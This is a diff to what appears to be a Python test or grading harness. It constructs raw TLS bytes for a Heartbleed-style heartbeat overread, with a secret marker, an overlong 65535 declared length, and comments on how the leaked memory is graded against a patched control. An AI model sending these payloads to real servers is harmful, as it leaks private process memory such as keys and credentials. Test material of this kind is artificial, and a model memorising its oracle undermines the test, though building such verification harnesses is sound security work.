@@ -631,14 +631,12 @@ P4_SECRET_MARKER = b"sovereign-p4-secret-marker"
 # parks the marker in the persistent record buffer (rbuf[17..43], below the
 # 14-byte overwrite of the next heartbeat, inside its 65535-byte read-overrun
 # window). Verified live against a production s_server (528-byte flight).
-# The seed hello plants the marker inside a padding extension (RFC 7685,
-# ignored by the server) so it sits ~50 bytes deep in the persistent record
-# buffer — beyond the 52-byte clean hello and the 14-byte heartbeat of the
-# heartbeat connection (which overwrites rbuf[0..52] and [52..66]) and thus
-# inside the heartbeat's forward-copy overread window. The heartbeat itself
-# rides BEHIND a completed ClientHello on the same connection (a bare
-# heartbeat as the first record is 'unknown protocol' at the s23 layer).
-P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x5f])
+# The heartbeat carries the marker IN its declared-65535 payload: the
+# vulnerable memcpy echoes the payload first (so the marker opens the reply)
+# and then overruns the 32-byte record into kilobytes of process memory —
+# graded by the overrun length plus the marker; the 1.0.1g control rejects
+# the oversized payload and replies nothing. The prior-connection seed hello
+# stays as the rbuf-warming differential setup (N2), not as the oracle.
                     + bytes([0x01, 0x00, 0x00, 0x5b, 0x03, 0x01])
                     + b"P4" * 16
                     + b"\x00"
@@ -647,8 +645,10 @@ P4_SECRET_RECORD = (bytes([0x16, 0x03, 0x01, 0x00, 0x5f])
                     + b"\x00\x30"
                     + b"\x00\x15\x00\x2c"
                     + b"Q" * 12 + P4_SECRET_MARKER + b"Q" * 6)
-P4_HB_TXN = (b"\x18\x03\x01" + b"\x00\x09"
-             + b"\x01" + b"\xff\xff" + b"uid" + b"PPP")
+P4_HB_TXN = (b"\x18\x03\x01"
+             + b"\x00\x20"                       # record payload 32B
+             + b"\x01" + b"\xff\xff"            # heartbeat type + the overlong length
+             + P4_SECRET_MARKER + b"PPP")
 # Positive control (both legs answer this): a minimal ClientHello; the reply
 # starts with the handshake record type 0x16 0x03.
 P4_CLIENT_HELLO = (bytes([0x16, 0x03, 0x01, 0x00, 0x2f,
